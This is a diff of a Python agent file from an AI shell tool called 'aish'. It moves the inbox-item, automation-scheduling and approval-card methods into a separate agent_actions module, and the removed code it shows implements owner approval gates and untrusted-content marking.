-        restore are refused with no card unless a person sent this task; when
-        one did, they are applied at once with NO card (the owner's decision of
-        2026-11-12) — except resolving an item that carries a caution mark,
-        which ALWAYS keeps its card: no message can waive it, since a chip the
-        model writes in a mail-tainted chat sends whatever words it chose. The
-        vouch verbs keep their card. Every outcome is an `item_act` step the
-        chat draws as a row in the turn (contract §3.25), so what was marked
-        reaches him in code's words whatever the model says. Only a save
-        answers SAVED — the one result that may confirm a resolution."""
-        state_dir = Path(self.state_dir) if self.state_dir else paths.state_home()
-        action = str(args.get("action") or "list").strip()
-        if action in mailitemtool.LOOK_ACTIONS:
-            body = mailitemtool.list_text(state_dir)
-            return (mailitemtool.LOOK_NOTE + web.UNTRUSTED_NOTE
-                    + provenance.disarm_markers(body))
-        if action not in mailitemtool.CHANGE_ACTIONS:
-            return f"ERROR: action must be one of {', '.join(mailitemtool.ACTIONS)}."
-        if not self.task_from_owner:
-            self._emit_item_act(verb=action, outcome="blocked", carded=False,
-                                why="task not sent by the owner")
-            if action in mailitems.VERBS:
-                self._cardless.add_line(mailitemtool.NOT_FROM_OWNER_LINE)
-            return _gate_outcome(ITEMS_CHANGE_NOT_FROM_OWNER, decision="blocked")
-        try:
-            planned = mailitemtool.plan(state_dir, {**args, "action": action})
-        except mailitemtool.ItemError as exc:
-            return f"ERROR: {exc}. NOT SAVED: nothing changed."
-        item_act = {"verb": action, "anchor": planned.anchor, **planned.row}
-        if action in mailitems.VERBS and not (action == mailitems.RESOLVE and planned.cautioned):
-            applied = mailitemtool.apply(state_dir, planned, source=self._act_source(),
-                                         now=mailitemtool.clock(), carded=False)
-            self._emit_item_act(**item_act, carded=False,
-                                outcome="applied" if applied.ok else "not_applied",
-                                items=list(planned.items) if applied.ok else [])
-            self._note(f"→ inbox_items: {action}" + ("" if applied.ok else " (not saved)"))
-            # What changed with no card is said in aish's voice on the
-            # delivered answer — the owner-opted vault write's precedent — so
-            # it reaches him whatever the model writes, live and cold.
-            self._cardless.add_line(planned.result if applied.ok else planned.unsaved)
-            if applied.ok:
-                self.cardless_this_task += 1
-            if not applied.ok:
-                return _gate_outcome(applied.text, decision="blocked")
-            return (mailitemtool.ASKED_NOTE + web.UNTRUSTED_NOTE
-                    + provenance.disarm_markers(applied.text))
-        if self.approve_tool is None:
-            return _gate_outcome(ITEMS_NO_APPROVER, decision="blocked")
-        preview = planned.sentence
-        # The card carries the TYPED fields only, as the case verbs' does.
-        decision = self._ask_owner(ASKED_BY_ITEMS, "inbox_items",
-                                   {"action": action, **planned.fields}, preview)
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            self._emit_item_act(**item_act, carded=True, outcome="denied")
-            return _gate_outcome(
-                _with_feedback(ITEMS_DENIED, decision.comment, card_said=preview),
-                decision="denied", comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            self._emit_item_act(**item_act, carded=True, outcome="held")
-            return _gate_outcome(
-                "NOT SAVED yet: nothing changes until a card is approved. "
-                + _tool_held("inbox_items", decision.comment, card_said=preview),
-                decision="held", comment=decision.comment,
-            )
-        if decision is None or decision is False:
-            self._emit_item_act(**item_act, carded=True, outcome="denied")
-            return _gate_outcome(ITEMS_DENIED, decision="denied")
-        applied = mailitemtool.apply(state_dir, planned, source=self._act_source(),
-                                     now=mailitemtool.clock())
-        self._emit_item_act(**item_act, carded=True,
-                            outcome="applied" if applied.ok else "not_applied",
-                            items=list(planned.items) if applied.ok else [])
-        self._note(f"→ inbox_items: {action}" + ("" if applied.ok else " (not saved)"))
-        if not applied.ok:
-            # Never under DONE_NOTE: a failed save in aish's "saved" voice is
-            # the false promise this tool exists to close.
-            return _gate_outcome(applied.text, decision="blocked")
-        return (mailitemtool.DONE_NOTE + web.UNTRUSTED_NOTE
-                + provenance.disarm_markers(applied.text))
+        return agent_actions.inbox_items(self, args)
 
     def _act_source(self) -> dict:
-        chat = ""
-        if self.current_session is not None:
-            try:
-                chat = Path(self.current_session()).stem
-            except Exception:  # noqa: BLE001 — a name is a label, never worth a call
-                chat = ""
-        return {"session": chat, "turn": self._turn}
+        return agent_actions.act_source(self)
 
     def _emit_item_act(self, **fields: Any) -> None:
-        """The `item_act` step (contract §3.25): logged AND drawn — the chat's
-        row for his act on an item is composed by the client from this record,
-        live and on replay alike, never relayed by the model."""
-        self._emit_step(kind="item_act", call=self._current_call(), **fields)
+        agent_actions.emit_item_act(self, **fields)
 
     @staticmethod
     def _automation_deny_prefixes() -> list[str]:
-        """The deny list the scheduler validates task files against, so this
-        and `/tasks` call a file a problem exactly when aish-web does."""
-        return load_prefixes(Path(os.environ.get("AISH_DENYLIST") or default_denylist()))
+        return agent_actions.automation_deny_prefixes()
 
     def _schedule_task(self, args: dict) -> str | tools.ToolOutcome:
-        """Propose an automation (epic #142 W2), or change, pause or delete one
-        that exists (#459). Validated and rendered by aish (the model never
-        writes the JSON), and written only through the diff-approval card,
-        whose note says in words what will run and, for a change, what
-        changes."""
-        if self.approve_write is None:
-            return "ERROR: no write approver available; cannot schedule work."
-        now = datetime.datetime.now().replace(microsecond=0)
-        task_id = str(args.get("id", "") or "").strip()
-        if not schedule.TASK_ID_RE.fullmatch(task_id):
-            return (f"ERROR: id {task_id!r} must be lowercase letters, digits and "
-                    "hyphens, e.g. 'eon-invoices'. Fix it and call schedule_task again.")
-        flags: dict[str, bool] = {}
-        for name in ("enabled", "delete"):
-            if args.get(name) is None:
-                continue
-            # Strict: models send the STRING "false", which is truthy.
-            value = {True: True, False: False, "true": True, "false": False}.get(
-                args[name].strip().lower() if isinstance(args[name], str) else args[name]
-            )
-            if value is None:
-                return f"ERROR: {name} must be true or false, got {args[name]!r}."
-            flags[name] = value
-        clear = args.get("clear") or []
-        if isinstance(clear, str):
-            clear = [clear]
-        if not isinstance(clear, list) or not all(isinstance(c, str) for c in clear):
-            return f"ERROR: clear must be a list of field names, got {clear!r}."
-        deny = self._automation_deny_prefixes()
-        target = schedule.automations_dir() / f"{task_id}.json"
-        if flags.get("delete"):
-            return self._delete_automation(task_id, target, args, now, deny)
-        if target.exists():
-            try:
-                raw_file = json.loads(target.read_text(encoding="utf-8"))
-                old = schedule.validate_task(raw_file, deny_prefixes=deny, as_of=now)
-                if old.id != task_id:
-                    raise schedule.InvalidTask(f"its id is {old.id!r}")
-            except (OSError, UnicodeDecodeError, ValueError) as exc:
-                if not (args.get("prompt") and (args.get("at") or args.get("cron"))):
-                    return (
-                        f"ERROR: {target.name} is not a runnable automation ({exc}), so "
-                        "aish will not change one field of it. Pass a complete task "
-                        "(prompt and at or cron) to replace it, or delete=true."
-                    )
-            else:
-                return self._edit_automation(old, target, args, flags, clear, now, deny)
-        if clear:
-            return f"ERROR: clear changes an existing automation, and there is no {task_id!r}."
-        raw: dict[str, Any] = {
-            "id": task_id,
-            "note": str(args.get("note", "") or "").strip(),
-            "prompt": str(args.get("prompt", "") or ""),
-            # Both or neither is passed through as-is: validate_task refuses
-            # anything but exactly one of the two.
-            # An empty string drops silently, as for the others: the card then
-            # shows no start (or end) line, so what is approved is what exists.
-            "schedule": {
-                k: args[k] for k in ("at", "cron", "from", "until") if args.get(k)
-            },
-            "enabled": flags.get("enabled", True),
-            "created": now.isoformat(),
-        }
-        for key in ("model", "cwd", "kind", "notify"):
-            if args.get(key):
-                raw[key] = args[key]
-        for key in ("allow", "sites"):
-            if args.get(key):
-                raw[key] = args[key]
-        # A one-shot is the owner delegating ONCE, at this moment, so it carries
-        # the browser he is using now (owner_ua). Set before validation and
-        # rendering, so the card's diff is exactly what lands on disk. Never on
-        # a cron task: recurring work is background by his rule.
-        psu_ua = self.plugin_env.get(owner_ua.ENV_KEY, "")
-        if psu_ua and "at" in raw["schedule"] and "cron" not in raw["schedule"]:
-            raw["psu_ua"] = psu_ua
-        try:
-            task = schedule.validate_task(raw, deny_prefixes=deny, now=now)
-        except schedule.InvalidTask as exc:
-            return f"ERROR: {exc}. Fix it and call schedule_task again."
-        plan = files.plan_write(str(target), task.render(), self.cwd)
-        if plan.error:
-            return f"ERROR: {plan.error}"
-        plan = dataclasses.replace(
-            plan, note=schedule.describe(task, now, replacing=not plan.is_new)
-        )
-        refused = self._automation_card(plan, task_id)
-        if refused is not None:
-            return refused
-        if task.recurring:
-            begins = (
-                f"; it starts at {task.start.isoformat(sep=' ', timespec='minutes')}, and no "
-                "occurrence before that ever runs"
-                if task.start is not None and task.start > now else ""
-            )
-            ends = (
-                f"; it ends at {task.until.isoformat(sep=' ', timespec='minutes')}, and no "
-                "occurrence after that ever runs" if task.until is not None else ""
-            )
-            nxt = self._next_run_words(task, now)
-            when = f"on the schedule `{task.cron}` ({nxt}{begins}{ends}). Each time"
-        else:
-            when = f"for {task.one_shot_at().isoformat(sep=' ', timespec='minutes')}. At that time"
-        watching = (
-            " As a monitor, each run compares against the previous run's snapshot "
-            f"and notifies the user per notify={task.notify}." if task.monitor else ""
-        )
-        return (
-            f"Scheduled '{task.id}' {when} aish runs it in a new chat; anything that "
-            f"needs approval will wait for the user there.{watching} Tell the user it is "
-            "scheduled — do not also set a reminder."
-        )
+        return agent_actions.schedule_task(self, args)
 
     @staticmethod
     def _next_run_words(task: "schedule.Task", now: datetime.datetime) -> str:
-        # The clipped helper, never `cron_next` raw: a raw next would name a
-        # run before `from` (or after `until`) that will never start.
-        return schedule.next_runs_words(task, now)
+        return agent_actions.next_run_words(task, now)
 
     def _edit_automation(
         self, old: "schedule.Task", target: Path, args: dict, flags: dict[str, bool],
         clear: list[str], now: datetime.datetime, deny: list[str],
     ) -> str | tools.ToolOutcome:
-        """Change ONLY what the call names (#459). The file's task is the base,
-        so a field the model left out is kept, never reset — the replace this
-        used to be re-enabled a paused task and dropped what it was not sent."""
-        change: dict[str, Any] = {
-            key: args[key]
-            for key in ("at", "cron", "from", "until", "prompt", "note", "model", "cwd",
-                        "kind", "notify", "allow", "sites")
-            if args.get(key)
-        }
-        if "enabled" in flags:
-            change["enabled"] = flags["enabled"]
-        try:
-            raw = schedule.edited(old, change, clear)
-            # The creation-time checks (a time already past, an end before the
-            # next run) apply only when the schedule itself is what changes: a
-            # note edit on a one-shot whose time has passed is not a new time.
-            moved = raw["schedule"] != old.schedule
-            task = schedule.validate_task(
-                raw, deny_prefixes=deny, now=now if moved else None, as_of=now
-            )
-        except schedule.InvalidTask as exc:
-            return f"ERROR: {exc}. Fix it and call schedule_task again."
-        if task.enabled != old.enabled:
-            refusal = automation_admin.toggle_refusal(old, task.enabled, now)
-            if refusal:
-                return f"ERROR: {refusal}."
-        delta = schedule.changes(old, task)
-        if not delta:
-            return (f"Nothing to change: '{old.id}' already is what was asked. Tell the "
-                    "user it is already so.")
-        plan = files.plan_write(str(target), task.render(), self.cwd)
-        if plan.error:
-            return f"ERROR: {plan.error}"
-        note = (
-            "Changes:\n" + "\n".join(f"  · {line}" for line in delta) + "\n\n"
-            + schedule.describe(task, now, replacing=True)
+        return agent_actions.edit_automation(
+            self, old, target, args, flags, clear, now, deny
         )
-        refused = self._automation_card(dataclasses.replace(plan, note=note), old.id)
-        if refused is not None:
-            return refused
-        if not task.enabled:
-            stands = "It is paused: nothing runs until it is resumed."
-        elif task.recurring:
-            stands = f"It runs on `{task.cron}` ({self._next_run_words(task, now)})."
-        else:
-            stands = (f"It runs once, at "
-                      f"{task.one_shot_at().isoformat(sep=' ', timespec='minutes')}.")
-        # What the scheduler does with the change (`since`, scheduler.py): a
-        # new cron expr starts from now, so a run the old one missed is gone;
-        # an unchanged one keeps its place, so a run already due starts with
-        # this version.
-        if task.recurring and task.enabled and task.cron != old.cron:
-            stands += " The new schedule counts from now: no earlier run fires."
-        elif task.recurring and task.enabled:
-            stands += " A run already due and not yet started will start with this version."
-        return f"Changed '{old.id}': " + "; ".join(delta) + f". {stands}"
 
     def _delete_automation(
         self, task_id: str, target: Path, args: dict, now: datetime.datetime,
         deny: list[str],
     ) -> str | tools.ToolOutcome:
-        """Delete one automation, on a card that says so (#459). A problem file
-        may be deleted too — that is the way on for one."""
-        others = sorted(
-            key for key, value in args.items()
-            # `False` is NOT empty here: `enabled: false` beside delete=true is
-            # a pause intent, and must not reach a Delete card unremarked.
-            if key not in ("id", "delete") and value not in (None, "", [])
-        )
-        if others:
-            return (f"ERROR: delete=true takes only id; also passed: {', '.join(others)}. "
-                    "Call schedule_task again with id and delete=true only.")
-        try:
-            automation_admin.automation_file(task_id)
-            text = target.read_text(encoding="utf-8")
-        except automation_admin.AdminError as exc:
-            return f"ERROR: {exc}."
-        except (OSError, UnicodeDecodeError) as exc:
-            return (f"ERROR: cannot read {target.name} ({exc}); the user can delete it "
-                    f"with /tasks delete {task_id}.")
-        task: schedule.Task | None = None
-        problem = ""
-        try:
-            task = schedule.validate_task(json.loads(text), deny_prefixes=deny, as_of=now)
-        except (ValueError, schedule.InvalidTask) as exc:
-            problem = str(exc)
-        plan = files.WritePlan(
-            target, str(target), text, "", False, remove=True,
-            note=schedule.describe_deletion(task_id, task, problem, now),
-        )
-        refused = self._automation_card(plan, task_id)
-        if refused is not None:
-            return refused
-        return (f"Deleted automation '{task_id}'. aish-web drops its schedule state and any "
-                "monitor snapshot the next time it reads the folder.")
+        return agent_actions.delete_automation(self, task_id, target, args, now, deny)
 
     def _automation_card(
         self, plan: "files.WritePlan", task_id: str
     ) -> str | tools.ToolOutcome | None:
-        """Ask the write card, and on approval publish the plan — or say why
-        not. None means it landed.
-
-        The file is re-read at commit: a card can stay open for minutes (346 s
-        in the session that filed #459), and the owner may pause or edit the
-        same automation meanwhile — the approved bytes must not silently undo
-        that. A change in that window refuses the write; the check and the
-        rename are not one atomic step, and that last instant is not closed."""
-        assert self.approve_write is not None  # _schedule_task refuses without one
-        decision = self.approve_write(plan)
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            return _gate_outcome(
-                _with_feedback(WRITE_DENIED, decision.comment, card_said=None),
-                decision="denied",
-                comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            return _gate_outcome(
-                WRITE_HELD_FOR_ADJUSTMENT.format(comment=decision.comment),
-                decision="held",
-                comment=decision.comment,
-            )
-        if not decision:
-            return _gate_outcome(WRITE_DENIED, decision="denied")
-        try:
-            current: str | None = (
-                plan.target.read_text(encoding="utf-8") if plan.target.exists() else None
-            )
-        except (OSError, UnicodeDecodeError):
-            current = "\0unreadable"
-        if current != (None if plan.is_new else plan.old):
-            return AUTOMATION_CHANGED_WHILE_OPEN.format(path=plan.target.name, task_id=task_id)
-        state_root = Path(self.state_dir) if self.state_dir else paths.state_home()
-        try:
-            if plan.remove:
-                plan.target.unlink()
-                schedule.unadmit_task(state_root, task_id)
-            else:
-                paths.ensure_private_dir(plan.target.parent)
-                atomic_write.publish(plan.target, plan.new, encoding="utf-8", private=True)
-                schedule.admit_task(state_root, task_id, plan.new)
-        except OSError as exc:
-            return f"ERROR: cannot write {plan.target}: {exc}"
-        return None
+        return agent_actions.automation_card(self, plan, task_id)
 
     def _parse_cd(self, command: str) -> str | None:
         """Detect a bare `cd <dir>`. For the user (! prefix) it changes agent
